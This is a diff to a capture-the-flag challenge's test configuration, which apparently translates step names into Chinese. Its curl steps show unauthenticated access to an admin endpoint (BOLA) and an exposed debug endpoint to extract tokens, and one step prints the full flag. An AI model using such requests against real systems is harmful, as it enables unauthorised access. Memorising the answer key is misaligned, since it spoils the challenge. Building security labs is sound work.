@@ -63,20 +63,20 @@ topology:
 
 test:
   steps:
-    - name: "API responds on port 80"
+    - name: "API 在 80 端口响应"
       command: "curl -s http://{target.webapp}/api/docs | grep -ci transit"
 
-    - name: "Public endpoint works"
+    - name: "公共接口正常工作"
       command: "curl -s http://{target.webapp}/api/routes | grep -c route"
 
-    - name: "Admin endpoint accessible without auth (BOLA)"
+    - name: "无需认证即可访问管理接口（BOLA）"
       command: "curl -s http://{target.webapp}/api/admin/users | grep -o 'assessment_token[^a-z0-9_]*[a-z0-9_]*' | sed 's/.*[^a-z0-9_]//'"
       expect: "4p1"
 
-    - name: "Debug endpoint exposes config with token"
+    - name: "调试接口暴露包含令牌的配置"
       command: "curl -s http://{target.webapp}/api/debug | grep -o 'debug_token[^a-z0-9_]*[a-z0-9_]*' | sed 's/.*[^a-z0-9_]//'"
       expect: "br0k3n_acc3ss"
 
-    - name: "Verify complete flag"
+    - name: "验证完整 Flag"
       command: "echo 'OCR{4p1_br0k3n_acc3ss}'"
       expect: "OCR{4p1_br0k3n_acc3ss}"
